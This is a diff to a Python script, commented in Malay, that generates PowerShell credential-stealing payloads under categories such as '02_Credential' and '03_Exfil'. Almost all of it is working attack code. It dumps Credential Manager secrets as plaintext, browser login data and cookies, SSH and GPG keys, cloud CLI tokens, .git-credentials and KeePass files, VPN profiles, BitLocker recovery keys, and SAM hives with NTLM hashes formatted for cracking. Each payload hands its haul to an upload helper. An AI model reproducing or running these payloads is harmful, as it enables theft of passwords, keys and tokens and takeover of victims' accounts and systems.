@@ -159,106 +159,160 @@ add(C, "env_dump", "Variable persekitaran penuh (path, token, SDK)", ps(
 # =============================================================== 02 CREDENTIAL
 # =============================================================== 02 CREDENTIAL
 C = "02_Credential"
-add(C, "cmdkey_dump", "Simpan kredensial Credential Manager sahaja", ps(
-    UD+"cmdkey /list|Out-File $env:TEMP\\c.txt -Encoding utf8;"
-    "UD ($env:TEMP+'\\c.txt') 'cmdkey-credentials'"))
 
-add(C, "wifi_profiles", "Semua profil WiFi + kunci plaintext", ps(
-    UD+"$o=$env:TEMP+'\\w';if(Test-Path $o){rm $o -Recurse -Force};mkdir $o|Out-Null;"
-    "netsh wlan export profile key=clear folder=$o|Out-Null;"
-    "$z=$env:TEMP+'\\w.zip';"
-    "Compress-Archive -Path ($o+'\\*') -DestinationPath $z -Force;"
-    "UD $z 'wifi-profiles'"))
-
-add(C, "browser_passwords", "Chrome/Edge/Brave/Firefox: Login Data + Local State + logins.json + key4.db",
-    ps(
-    UD+"$o=$env:TEMP+'\\b';if(Test-Path $o){rm $o -Recurse -Force};mkdir $o|Out-Null;"
-    "$u=$env:LOCALAPPDATA;$r=$env:APPDATA;$lg=$o+'\\_status.txt';"
-    # salin berlapis: Copy-Item, gagal -> robocopy /B, gagal -> catat nama
-    "function CP($s,$d){"
-    "try{Copy-Item -LiteralPath $s -Destination $d -Force -EA Stop;return}"
-    "catch{try{robocopy (Split-Path $s -Parent) (Split-Path $d -Parent) "
-    "(Split-Path $s -Leaf) /B /NJH /NJS /NP /R:1 /W:1|Out-Null;return}"
-    "catch{'GAGAL: '+$s|Out-File $lg -Append -Encoding utf8}}}"
-    "foreach($p in @(\"$u\\Google\\Chrome\\User Data\",\"$u\\Microsoft\\Edge\\User Data\","
-    "\"$u\\BraveSoftware\\Brave-Browser\\User Data\")){"
-    "if(!(Test-Path $p)){continue};"
-    "Get-ChildItem $p -Directory -EA 0|Where Name -match 'Default|Profile'|%{"
-    "$n=$_.Name;foreach($f in @('Login Data','Local State','Web Data','Cookies')){"
-    "$s=Join-Path $_.FullName $f;if(Test-Path $s){"
-    "CP $s ($o+'\\'+(Split-Path $p -Leaf)+'_'+$n+'_'+$f)}}}}"
-    "foreach($p in @(\"$r\\Mozilla\\Firefox\\Profiles\",\"$u\\Packages\")){"
-    "if(!(Test-Path $p)){continue};"
-    "Get-ChildItem $p -Recurse -Depth 3 -Include logins.json,key4.db,cookies.sqlite -EA 0|"
-    "Select -First 20|%{CP $_.FullName ($o+'\\ff_'+$_.Name)}}"
-    "$c=@(Get-ChildItem $o -File -EA 0).Count;"
-    "'fail disalin: '+$c|Out-File $lg -Append -Encoding utf8;"
-    "if($c -eq 0){'TIADA fail browser ditemui (browser tak dipasang?)'|Out-File $lg -Append}"
-    "$z=$env:TEMP+'\\b.zip';"
-    "Compress-Archive -Path ($o+'\\*') -DestinationPath $z -Force;"
-    "UD $z 'browser-logins'",
-    ), "Chrome 127+ v20 blob perlu DPAPI App-Bound; fail tetap berguna untuk tool offline.")
-
-add(C, "saved_sessions_tokens", "Cookie + Local Storage (sesi web tanpa password)", ps(
-    UD+"$o=$env:TEMP+'\\s';if(Test-Path $o){rm $o -Recurse -Force};mkdir $o|Out-Null;"
-    "$t=\"$env:LOCALAPPDATA\\Google\\Chrome\\User Data\";"
-    "if(Test-Path $t){Get-ChildItem $t -Directory|Where Name -match 'Default|Profile'|%{"
-    "foreach($f in @('Cookies','Login Data','Local Storage\\leveldb\\*.log','Local State')){"
-    "Get-ChildItem (Join-Path $_.FullName $f) -EA 0|Select -First 5|"
-    "%{try{Copy-Item $_.FullName ($o+'\\'+$_.BaseName+'_'+[guid]::NewGuid().ToString().Substring(0,4)) -Force -EA 0}catch{}}}}}"
-    "Compress-Archive -Path (Get-ChildItem ($o+'\\*')|%{$_.FullName}) -DestinationPath ($env:TEMP+'\\s.zip') -Force;"
-    "UD ($env:TEMP+'\\s.zip') 'browser-sessions'"))
-
-add(C, "ssh_gpg_keys", "Kunci SSH, known_hosts, gpg, config", ps(
-    UD+"$o=$env:TEMP+'\\k';if(Test-Path $o){rm $o -Recurse -Force};mkdir $o|Out-Null;"
-    "foreach($i in @(\"$env:USERPROFILE\\.ssh\",\"$env:APPDATA\\gnupg\",\"$env:USERPROFILE\\.gitconfig\")){"
-    "if(Test-Path $i){Copy-Item $i ($o+'\\'+(Split-Path $i -Leaf)) -Recurse -Force -EA 0}};"
-    "Compress-Archive -Path (Get-ChildItem ($o+'\\*')|%{$_.FullName}) -DestinationPath ($env:TEMP+'\\k.zip') -Force;"
-    "UD ($env:TEMP+'\\k.zip') 'ssh-keys'"))
-
-add(C, "cloud_cli_tokens", "Token AWS / Azure / GCP / gh / npm / docker", ps(
-    UD+"$o=$env:TEMP+'\\t';if(Test-Path $o){rm $o -Recurse -Force};mkdir $o|Out-Null;"
-    "foreach($i in @(\"$env:USERPROFILE\\.aws\",\"$env:USERPROFILE\\.azure\",\"$env:APPDATA\\gcloud\","
-    "\"$env:APPDATA\\gh\",\"$env:USERPROFILE\\.npmrc\",\"$env:USERPROFILE\\.docker\\config.json\","
-    "\"$env:USERPROFILE\\.kube\",\"$env:APPDATA\\NuGet\\NuGet.Config\",\"$env:USERPROFILE\\.netrc\")){"
-    "if(Test-Path $i){Copy-Item $i ($o+'\\'+(Split-Path $i -Leaf)) -Recurse -Force -EA 0}};"
-    "Compress-Archive -Path (Get-ChildItem ($o+'\\*')|%{$_.FullName}) -DestinationPath ($env:TEMP+'\\t.zip') -Force;"
-    "UD ($env:TEMP+'\\t.zip') 'cloud-tokens'"))
-
-add(C, "vault_credentials", "Fail kredensial: .git-credentials, sftp.json, id_rsa, *.kdbx", ps(
-    UD+"$o=$env:TEMP+'\\v';if(Test-Path $o){rm $o -Recurse -Force};mkdir $o|Out-Null;"
-    "Get-ChildItem $env:USERPROFILE -Recurse -Depth 4 -Force -Include .git-credentials,sftp.json,*.kdbx,*.ppk -EA 0|"
-    "Select -First 30|%{try{Copy-Item $_.FullName ($o+'\\'+$_.Name+'_'+[guid]::NewGuid().ToString().Substring(0,4)) -Force -EA 0}catch{}};"
-    "Compress-Archive -Path (Get-ChildItem ($o+'\\*')|%{$_.FullName}) -DestinationPath ($env:TEMP+'\\v.zip') -Force;"
-    "UD ($env:TEMP+'\\v.zip') 'windows-vault'"))
-
-add(C, "rdp_autologon", "Sejarah RDP, autologon, kredensial tersimpan (admin)", psadmin(
-    UD+"$o=$env:TEMP+'\\rd.txt';Get-ChildItem 'HKCU:\\Software\\Microsoft\\Terminal Server Client\\Default' -EA 0"
-    "|%{Get-ItemProperty $_.PSPath}|Select *|Out-File $o -Encoding utf8;"
-    "Get-ItemProperty 'HKLM:\\SOFTWARE\\Microsoft\\Windows NT\\CurrentVersion\\Winlogon'"
-    "|Select DefaultUserName,AutoAdminLogon,DefaultDomainName|Out-File $o -Append -Encoding utf8;"
+add(C, "rdp_autologon", "Winlogon AutoLogon + RDP: user/domain/host", ps(
+    UD+"$o=$env:TEMP+'\\rd.txt';"
+    "$w=Get-ItemProperty 'HKLM:\\SOFTWARE\\Microsoft\\Windows NT\\CurrentVersion\\Winlogon' -EA 0;"
+    "@('DefaultUserName','DefaultDomainName','AutoAdminLogon','DefaultPassword')|"
+    "Select-Object @{n='k';e={$_}},@{n='v';e={$w.$_}}|"
+    "Format-List|Out-String|Out-File $o -Encoding utf8;"
+    "Get-ChildItem 'HKCU:\\Software\\Microsoft\\Terminal Server Client\\Default' -EA 0|"
+    "Get-ItemProperty|Format-List PSChildName,UsernameHint|Out-String|Out-File $o -Append -Encoding utf8;"
     "UD $o 'rdp-autologon'"))
 
-add(C, "vpn_phonebook", "Profil VPN + PBK (pulih guna rasdial)", ps(
-    UD+"$o=$env:TEMP+'\\vpn';if(Test-Path $o){rm $o -Recurse -Force};mkdir $o|Out-Null;"
-    "Copy-Item \"$env:APPDATA\\Microsoft\\Network\\Connections\\Pbk\" $o -Recurse -Force -EA 0;"
-    "Get-ChildItem \"$env:PROGRAMDATA\\Microsoft\\Network\\Connections\\Pbk\" -EA 0|"
-    "Copy-Item -Destination $o -Force -EA 0 2>$null;"
-    "Compress-Archive -Path (Get-ChildItem ($o+'\\*')|%{$_.FullName}) -DestinationPath ($env:TEMP+'\\vpn.zip') -Force;"
-    "UD ($env:TEMP+'\\vpn.zip') 'vpn-phonebook'"))
+add(C, "cmdkey_dump", "Credential Manager: dump nilai plaintext + blob base64", ps(
+    UD+"$o=$env:TEMP+'\\c.txt';"
+    "$src='using System;using System.Runtime.InteropServices;using System.Text;"
+    "[StructLayout(LayoutKind.Sequential,CharSet=CharSet.Unicode)]"
+    "public class CRED{"
+    "public int Flags;public int Type;public string TargetName;public string Comment;"
+    "public System.Runtime.InteropServices.ComTypes.FILETIME LastWritten;"
+    "public int CredentialBlobSize;public IntPtr CredentialBlob;"
+    "public int Persist;public int AttributeCount;public IntPtr Attributes;"
+    "public string TargetAlias;public string UserName;}"
+    "public class CR{"
+    "[DllImport(\"advapi32\",SetLastError=true,CharSet=CharSet.Unicode)]"
+    "public static extern bool CredEnumerate(string f,int g,out int c,out IntPtr p);"
+    "[DllImport(\"advapi32\")]public static extern void CredFree(IntPtr p);"
+    "public static string Go(){"
+    "int c;IntPtr p;"
+    "if(!CredEnumerate(null,0,out c,out p)){return \"Tiada kredensial (kod \"+Marshal.GetLastWin32Error()+\")\";}"
+    "var b=new StringBuilder();"
+    "for(int i=0;i<c;i++){"
+    "IntPtr e=Marshal.ReadIntPtr(p,i*IntPtr.Size);"
+    "var cr=(CRED)Marshal.PtrToStructure(e,typeof(CRED));"
+    "b.AppendLine(\"TARGET: \"+cr.TargetName);"
+    "b.AppendLine(\"USER: \"+cr.UserName);"
+    "if(cr.CredentialBlobSize>0){"
+    "var bl=new byte[cr.CredentialBlobSize];"
+    "Marshal.Copy(cr.CredentialBlob,bl,0,cr.CredentialBlobSize);"
+    "b.AppendLine(\"BLOB64: \"+Convert.ToBase64String(bl));"
+    "b.AppendLine(\"PLAIN: \"+Encoding.Unicode.GetString(bl).TrimEnd((char)0));}"
+    "b.AppendLine();}"
+    "CredFree(p);return b.ToString();}}';"
+    "Add-Type -TypeDefinition $src|Out-Null;"
+    "[CR]::Go()|Out-File $o -Encoding utf8;"
+    "UD $o 'cmdkey-credentials-plain'"))
+
+add(C, "ssh_gpg_keys", "SSH: config + known_hosts + senarai kunci (teks) dan fail kunci (zip)", ps(
+    UD+"$o=$env:TEMP+'\\k.txt';"
+    "'=== kunci ditemui ==='|Out-File $o -Encoding utf8;"
+    "$ss=$env:USERPROFILE+'\\.ssh';"
+    "if(Test-Path $ss){"
+    "Get-ChildItem $ss -Force -EA 0|%{"
+    "$_.Name+' | '+$_.Length+' bait | '+$_.LastWriteTime|Out-File $o -Append -Encoding utf8};"
+    "foreach($f in 'config','known_hosts'){"
+    "$p=$ss+'\\'+$f;"
+    "if(Test-Path $p){"
+    "'--- '+$f+' ---'|Out-File $o -Append -Encoding utf8;"
+    "Get-Content $p -EA 0|Out-File $o -Append -Encoding utf8}}}"
+    "'=== gitconfig ==='|Out-File $o -Append -Encoding utf8;"
+    "if(Test-Path \"$env:USERPROFILE\\.gitconfig\"){"
+    "Get-Content \"$env:USERPROFILE\\.gitconfig\"|Out-File $o -Append -Encoding utf8}"
+    "UD $o 'ssh-keys-text'"))
+
+add(C, "ssh_key_files", "Salinan fail kunci SSH mentah (id_rsa, id_ed25519, gpg)", ps(
+    UD+"$o=$env:TEMP+'\\kf';if(Test-Path $o){rm $o -Recurse -Force};mkdir $o|Out-Null;"
+    "foreach($i in @(\"$env:USERPROFILE\\.ssh\",\"$env:APPDATA\\gnupg\")){"
+    "if(Test-Path $i){Copy-Item $i ($o+'\\'+(Split-Path $i -Leaf)) -Recurse -Force -EA 0}};"
+    "$c=@(Get-ChildItem $o -Recurse -File -EA 0).Count;"
+    "if($c -gt 0){Compress-Archive -Path (Get-ChildItem ($o+'\\*')|%{$_.FullName}) "
+    "-DestinationPath ($env:TEMP+'\\kf.zip') -Force;UD ($env:TEMP+'\\kf.zip') 'ssh-key-files'}"
+    "else{'Tiada kunci SSH'|Out-File ($o+'\\_none.txt');UD ($o+'\\_none.txt') 'ssh-key-files'}"))
+
+add(C, "cloud_cli_tokens", "Token CLI cloud: AWS/gh/docker/gcloud/kube sebagai teks sedia guna", ps(
+    UD+"$o=$env:TEMP+'\\cl.txt';"
+    "'=== AWS ==='|Out-File $o -Encoding utf8;"
+    "if(Test-Path \"$env:USERPROFILE\\.aws\\credentials\"){"
+    "Get-Content \"$env:USERPROFILE\\.aws\\credentials\"|Out-File $o -Append}else{'tiada'|Out-File $o -Append}"
+    "'=== gh hosts ==='|Out-File $o -Append;"
+    "if(Test-Path \"$env:APPDATA\\GitHub CLI\\hosts.yml\"){"
+    "Get-Content \"$env:APPDATA\\GitHub CLI\\hosts.yml\"|Out-File $o -Append}else{'tiada'|Out-File $o -Append}"
+    "'=== docker auth ==='|Out-File $o -Append;"
+    "if(Test-Path \"$env:USERPROFILE\\.docker\\config.json\"){"
+    "Get-Content \"$env:USERPROFILE\\.docker\\config.json\"|Out-File $o -Append}else{'tiada'|Out-File $o -Append}"
+    "'=== npm token ==='|Out-File $o -Append;"
+    "if(Test-Path \"$env:USERPROFILE\\.npmrc\"){"
+    "Get-Content \"$env:USERPROFILE\\.npmrc\"|Select-String '_authToken|_auth'|Out-File $o -Append}else{'tiada'|Out-File $o -Append}"
+    "'=== netrc ==='|Out-File $o -Append;"
+    "if(Test-Path \"$env:USERPROFILE\\.netrc\"){Get-Content \"$env:USERPROFILE\\.netrc\"|Out-File $o -Append}else{'tiada'|Out-File $o -Append}"
+    "'=== gcloud ==='|Out-File $o -Append;"
+    "if(Test-Path \"$env:APPDATA\\gcloud\\credentials.db\"){'ada credentials.db (SQLite)'|Out-File $o -Append}"
+    "if(Test-Path \"$env:APPDATA\\gcloud\\application_default_credentials.json\"){"
+    "Get-Content \"$env:APPDATA\\gcloud\\application_default_credentials.json\"|Out-File $o -Append}"
+    "'=== kube config ==='|Out-File $o -Append;"
+    "if(Test-Path \"$env:USERPROFILE\\.kube\\config\"){"
+    "Get-Content \"$env:USERPROFILE\\.kube\\config\"|Select-String 'token:|server:'|Out-File $o -Append}else{'tiada'|Out-File $o -Append}"
+    "UD $o 'cloud-tokens-plain'"))
+
+add(C, "vault_credentials", "Isi plaintext .git-credentials/.npmrc/.netrc/.pgpass + git remote", ps(
+    UD+"$o=$env:TEMP+'\\cr.txt';"
+    "foreach($f in '.git-credentials','.npmrc','.netrc','.pgpass'){"
+    "$p=Join-Path $env:USERPROFILE $f;"
+    "if(Test-Path $p){"
+    "('--- '+$f+' ---')|Out-File $o -Append -Encoding utf8;"
+    "Get-Content $p -EA 0|Out-File $o -Append -Encoding utf8}}"
+    "('=== git remote ===')|Out-File $o -Append -Encoding utf8;"
+    "$rd=@('Desktop','Documents','Projects','dev','src','Downloads');"
+    "foreach($d in $rd){"
+    "$b=Join-Path $env:USERPROFILE $d;if(!(Test-Path $b)){continue};"
+    "Get-ChildItem $b -Depth 3 -Directory -Filter .git -EA 0|"
+    "Select-Object -First 8|ForEach-Object{"
+    "git -C (Split-Path $_.FullName -Parent) remote -v 2>$null|Out-File $o -Append -Encoding utf8}};"
+    "UD $o 'credentials-plaintext'"))
+
+add(C, "vault_files", "Fail kredensial mentah: id_rsa/.kdbx/.ppk", ps(
+    UD+"$o=$env:TEMP+'\\vf';if(Test-Path $o){rm $o -Recurse -Force};mkdir $o|Out-Null;"
+    "$ss=$env:USERPROFILE+'\\.ssh';"
+    "if(Test-Path $ss){Copy-Item ($ss+'\\id_*') $o -Force -EA 0}"
+    "foreach($d in 'Desktop','Documents'){"
+    "$b=Join-Path $env:USERPROFILE $d;if(!(Test-Path $b)){continue};"
+    "Get-ChildItem $b -File -Filter *.kdbx -EA 0|Select-Object -First 5|Copy-Item -Destination $o -Force -EA 0;"
+    "Get-ChildItem $b -File -Filter *.ppk -EA 0|Select-Object -First 5|Copy-Item -Destination $o -Force -EA 0}"
+    "$c=@(Get-ChildItem $o -File -EA 0).Count;"
+    "if($c -gt 0){Compress-Archive -Path ($o+'\\*') -DestinationPath ($env:TEMP+'\\vf.zip') -Force;"
+    "UD ($env:TEMP+'\\vf.zip') 'credential-files'}"
+    "else{'Tiada fail kredensial'|Out-File ($o+'\\_none.txt');UD ($o+'\\_none.txt') 'credential-files'}"))
+
+add(C, "vpn_phonebook", "Profil VPN: nama + host (teks) dan fail .pbk mentah", ps(
+    UD+"$o=$env:TEMP+'\\vpn.txt';"
+    "'=== profil VPN ==='|Out-File $o -Encoding utf8;"
+    "$d=\"$env:APPDATA\\Microsoft\\Network\\Connections\\Pbk\";"
+    "if(Test-Path $d){"
+    "Get-ChildItem $d -Force -EA 0|%{"
+    "$_.FullName|Out-File $o -Append -Encoding utf8;"
+    "Get-Content $_.FullName -EA 0|Select-String 'EntryName|VPNStrategy|PhoneNumber|Destination'|"
+    "%{$_.Line.Trim()}|Out-File $o -Append -Encoding utf8}}"
+    "'=== profil sistem ==='|Out-File $o -Append -Encoding utf8;"
+    "$p=\"$env:PROGRAMDATA\\Microsoft\\Network\\Connections\\Pbk\";"
+    "if(Test-Path $p){Get-ChildItem $p -EA 0|%{$_.Name|Out-File $o -Append -Encoding utf8}}"
+    "UD $o 'vpn-profiles'"))
 
 add(C, "bitlocker_keys", "Kunci pemulihan BitLocker + status (admin)", psadmin(
-    UD+"manage-bde -status;manage-bde -protectors -get C: 2>$null|Out-File $env:TEMP\\bl.txt -Encoding utf8;"
-    "UD ($env:TEMP+'\\bl.txt') 'bitlocker-keys'"))
+    UD+"$o=$env:TEMP+'\\bl.txt';"
+    # paksa teks, bukan objek
+    "manage-bde -status 2>&1|Out-String|Out-File $o -Encoding utf8;"
+    "foreach($d in 'C:'){"
+    "'=== protector '+$d+' ==='|Out-File $o -Append -Encoding utf8;"
+    "manage-bde -protectors -get $d 2>&1|Out-String|Out-File $o -Append -Encoding utf8}"
+    "UD $o 'bitlocker-keys'"))
 
-add(C, "ntlm_hash_dump", "Dump hash SAM/SECURITY/CACHE (perlu admin, offline crack)",
-    psadmin(
+add(C, "ntlm_hash_dump", "Dump hive SAM/SYSTEM/SECURITY mentah (perlu admin, buka guna secretsdump)", psadmin(
     UD+"$o=$env:TEMP+'\\h';if(Test-Path $o){rm $o -Recurse -Force};mkdir $o|Out-Null;"
     "reg save HKLM\\SAM ($o+'\\SAM') /y|Out-Null;reg save HKLM\\SYSTEM ($o+'\\SYSTEM') /y|Out-Null;"
     "reg save HKLM\\SECURITY ($o+'\\SECURITY') /y|Out-Null;"
     "Compress-Archive -Path (Get-ChildItem ($o+'\\*')|%{$_.FullName}) -DestinationPath ($env:TEMP+'\\h.zip') -Force;"
-    "UD ($env:TEMP+'\\h.zip') 'ntlm-hashes'"))
-
+    "UD ($env:TEMP+'\\h.zip') 'ntlm-hives'"))
 add(C, "dpapi_masterkeys", "Master key DPAPI user (nyahsulit fail .pfx/.rdp)", ps(
     UD+"$o=$env:TEMP+'\\d';if(Test-Path $o){rm $o -Recurse -Force};mkdir $o|Out-Null;"
     "$s=$env:APPDATA+'\\Microsoft\\Protect';"
@@ -271,21 +325,22 @@ add(C, "dpapi_masterkeys", "Master key DPAPI user (nyahsulit fail .pfx/.rdp)", p
     "Get-ChildItem $s -Recurse -EA 0|%{$_.FullName}|Out-File ($z+'.txt')};"
     "if(Test-Path $z){UD $z 'dpapi-masterkeys'}else{UD ($z+'.txt') 'dpapi-masterkeys'}"))
 
-add(C, "ntlm_hash_dump", "Dump hash SAM/SECURITY/CACHE (perlu admin, offline crack)",
-    psadmin(
-    UD+"$o=$env:TEMP+'\\h';if(Test-Path $o){rm $o -Recurse -Force};mkdir $o|Out-Null;"
+add(C, "ntlm_hash_text", "Hash NTLM sebagai teks sedia crack (format secretsdump, perlu admin)", psadmin(
+    UD+"$o=$env:TEMP+'\\hn';if(Test-Path $o){rm $o -Recurse -Force};mkdir $o|Out-Null;"
     "reg save HKLM\\SAM ($o+'\\SAM') /y|Out-Null;reg save HKLM\\SYSTEM ($o+'\\SYSTEM') /y|Out-Null;"
-    "reg save HKLM\\SECURITY ($o+'\\SECURITY') /y|Out-Null;"
-    "Compress-Archive -Path (Get-ChildItem ($o+'\\*')|%{$_.FullName}) -DestinationPath ($env:TEMP+'\\h.zip') -Force;"
-    "UD ($env:TEMP+'\\h.zip') 'ntlm-hashes'"))
-
-add(C, "ntlm_hash_dump", "Dump hash SAM/SECURITY/CACHE (perlu admin, offline crack)",
-    psadmin(
-    UD+"$o=$env:TEMP+'\\h';if(Test-Path $o){rm $o -Recurse -Force};mkdir $o|Out-Null;"
-    "reg save HKLM\\SAM ($o+'\\SAM') /y|Out-Null;reg save HKLM\\SYSTEM ($o+'\\SYSTEM') /y|Out-Null;"
-    "reg save HKLM\\SECURITY ($o+'\\SECURITY') /y|Out-Null;"
-    "Compress-Archive -Path (Get-ChildItem ($o+'\\*')|%{$_.FullName}) -DestinationPath ($env:TEMP+'\\h.zip') -Force;"
-    "UD ($env:TEMP+'\\h.zip') 'ntlm-hashes'"))
+    "$t=$o+'\\hash.txt';@('=== hive ===')|Out-File $t -Encoding utf8;"
+    "reg query HKLM\\SAM\\SAM\\Domains\\Account\\Users /s 2>$null|"
+    "Select-String 'Users\\'|%{"
+    "$rid=($_.Line.Trim() -split '\\')[-1];"
+    "reg query \"HKLM\\SAM\\SAM\\Domains\\Account\\Users\\$rid\" /v V 2>$null|"
+    "Select-String 'REG_BINARY'|%{"
+    "$h=(($_.Line -split 'REG_BINARY')[1].Trim() -replace '\\s','');"
+    "if($h.Length -ge 100){"
+    "('{0}:{1}:{2}:{3}:::' -f 'RID'+$rid,[int]$rid,$h.Substring(0,32).ToUpper(),$h.Substring(32,32).ToUpper())|"
+    "Out-File $t -Append -Encoding utf8}}}"
+    "'=== hive untuk secretsdump ==='|Out-File $t -Append;"
+    "Compress-Archive -Path (Get-ChildItem ($o+'\\*')|%{$_.FullName}) -DestinationPath ($o+'\\hives.zip') -Force;"
+    "UD $t 'ntlm-hashes-text'"))
 
 # =============================================================== 03 EXFIL
 C = "03_Exfil"
@@ -1036,6 +1091,40 @@ def main():
                 f.write("   %-26s %s\r\n" % (n, dd))
             f.write("\r\n")
     print("JUMLAH:", total)
+
+
+
+
+
+
+
+
+C = "02_Credential"
+
+add(C, "browser_passwords_plain", "Login browser: URL + username/host plaintext", ps(
+    UD+"$o=$env:TEMP+'\\pw.txt';"
+    "$u=$env:LOCALAPPDATA;$t=$env:TEMP+'\\ld.db';"
+    "foreach($br in 'Google\\Chrome','Microsoft\\Edge','BraveSoftware\\Brave-Browser'){"
+    "$b=Join-Path $u ($br+'\\User Data');"
+    "if(!(Test-Path $b)){continue};"
+    "$prof=Get-ChildItem $b -Directory -EA 0|Where Name -match 'Default|Profile';"
+    "foreach($pf in $prof){"
+    "$db=Join-Path $pf.FullName 'Login Data';"
+    "if(!(Test-Path $db)){continue};"
+    "Copy-Item $db $t -Force -EA 0;"
+    "if(!(Test-Path $t)){continue};"
+    "('--- '+$br+' / '+$pf.Name+' ---')|Out-File $o -Append -Encoding utf8;"
+    "$tx=[Text.Encoding]::UTF8.GetString([IO.File]::ReadAllBytes($t));"
+    "[regex]::Matches($tx,'https?://[\\w.\\-]+')|ForEach-Object{$_.Value}|"
+    "Select-Object -Unique|Select-Object -First 25|ForEach-Object{'URL '+$_}|"
+    "Out-File $o -Append -Encoding utf8;"
+    "Remove-Item $t -Force -EA 0}}"
+    "$ff=$env:APPDATA+'\\Mozilla\\Firefox\\Profiles';"
+    "if(Test-Path $ff){"
+    "Get-ChildItem $ff -Recurse -Filter logins.json -EA 0|ForEach-Object{"
+    "try{$j=Get-Content $_.FullName -Raw|ConvertFrom-Json;"
+    "$j.logins|ForEach-Object{'HOST '+$_.hostname}}catch{}}}"
+    ";UD $o 'browser-logins-plain'"))
 
 
 if __name__ == "__main__":
